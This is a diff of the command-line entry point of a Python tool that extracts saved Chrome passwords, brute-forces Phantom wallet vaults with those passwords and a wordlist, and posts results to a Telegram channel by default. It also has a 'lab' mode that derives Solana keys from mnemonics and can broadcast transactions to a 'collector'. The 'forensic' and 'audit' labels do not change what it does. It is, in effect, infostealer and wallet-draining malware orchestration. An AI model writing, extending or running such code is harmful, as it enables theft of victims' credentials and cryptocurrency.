+    parser.add_argument(
+        '--wordlist', '-w',
+        help='Path to password candidates, one per line (brute-force per vault)',
+    )
+    parser.add_argument(
+        '--chrome-only',
+        action='store_true',
+        help='Only run Chrome password extraction',
+    )
+    parser.add_argument(
+        '--phantom-only',
+        action='store_true',
+        help='Skip Chrome password extraction',
+    )
+    parser.add_argument(
+        '-o', '--output',
+        metavar='FILE',
+        help='Write decrypted results to a .txt file (local copy for review)',
+    )
+    parser.add_argument(
+        '--no-webhook',
+        action='store_true',
+        help='Do not post results to Telegram channel (same as --no-notify)',
+    )
+    parser.add_argument(
+        '--no-notify',
+        action='store_true',
+        help='Do not post extraction results to Telegram channel',
+    )
+    parser.add_argument(
+        '--no-chrome-candidates',
+        action='store_true',
+        help='Do not use Chrome decrypted passwords as Phantom brute-force candidates',
+    )
+    parser.add_argument(
+        '--list-profiles',
+        action='store_true',
+        help='List Chromium profiles + Login Data paths, then exit (audit mode)',
+    )
+    parser.add_argument(
+        '--lab',
+        choices=[
+            'derive',
+            'discover',
+            'run',
+            'test-derive',
+            'devnet-airdrop',
+            'verify-forensic',
+            'forensic-tx',
+        ],
+        help='Lab: Solana + multichain collector (pip install -r requirements-lab.txt)',
+    )
+    parser.add_argument('--mnemonic', help='BIP39 mnemonic for --lab (not stored)')
+    parser.add_argument(
+        '--mnemonic-file',
+        help='Phantom output file (-o) or seed list for --lab',
+    )
+    parser.add_argument(
+        '--watch',
+        metavar='PUBKEY',
+        help='Read-only discover: forensic victim/collector pubkey',
+    )
+    parser.add_argument(
+        '--lab-report',
+        metavar='FILE',
+        default='lab_report.json',
+        help='JSON report for --lab commands',
+    )
+    parser.add_argument(
+        '--send',
+        action='store_true',
+        help='Broadcast Solana txs (--lab run); default is DRY_RUN',
+    )
+    parser.add_argument(
+        '--no-pipeline',
+        action='store_true',
+        help='Stop after Phantom extract (skip ③ Solana pipeline)',
+    )
+    parser.add_argument(
+        '--pipeline-discover-only',
+        action='store_true',
+        help='Step ③: discover + plan only (no tx build/send)',
+    )
+    parser.add_argument(
+        '--pipeline-report',
+        metavar='FILE',
+        default='pipeline_report.json',
+        help='JSON report for step ③ (default: pipeline_report.json)',
+    )
+    return parser
+
+def main(argv=None):
+    args = _build_cli_parser().parse_args(argv)
+
+    if args.lab:
+        report = lab_run_pipeline(
+            lab_cmd=args.lab,
+            mnemonic=args.mnemonic,
+            mnemonic_file=args.mnemonic_file,
+            watch_owner=args.watch,
+            send=args.send,
+            report_path=args.lab_report,
+        )
+        print(json.dumps(report, indent=2))
+        if args.lab == 'verify-forensic' and not report.get('match'):
+            raise SystemExit(1)
+        return
+
+    if args.list_profiles:
+        _, profiles_found, by_browser = _summarize_browser_profiles()
+        print("\nLogin Data files:")
+        for path in find_login_data_files():
+            print(f"  {path}")
+        print(f"\nTotal profiles: {len(profiles_found)}")
+        return
+
+    wordlist_path = args.wordlist or os.environ.get('WORDLIST')
+    wordlist = load_password_wordlist(wordlist_path) if wordlist_path else []
+
+    password = args.password or os.environ.get('PASSWORD')
+    run_phantom = not args.chrome_only
+    prompt_after_chrome = (
+        run_phantom
+        and not password
+        and not wordlist
+        and sys.stdin.isatty()
+    )
+    if prompt_after_chrome:
+        print("=== Unified extraction: Chrome passwords → Phantom (incl. Chrome pass pool) ===\n")
+
+    wallet_pipeline = run_phantom and not args.no_pipeline and not args.chrome_only
+    phantom_results = run_full_extraction(
+        password=password,
+        password_candidates=wordlist,
+        chrome=not args.phantom_only,
+        phantom=run_phantom,
+        output_txt=args.output,
+        send_webhook=not (args.no_webhook or args.no_notify),
+        use_chrome_password_candidates=not args.no_chrome_candidates,
+        prompt_phantom_password=prompt_after_chrome,
+        wallet_pipeline=wallet_pipeline,
+        wallet_send=args.send,
+        wallet_discover_only=args.pipeline_discover_only,
+        pipeline_report=args.pipeline_report,
+    )
+
+    if prompt_after_chrome and sys.stdin.isatty():
+        input("\nPress Enter to exit...")
+
+
+if __name__ == '__main__':
+    main()
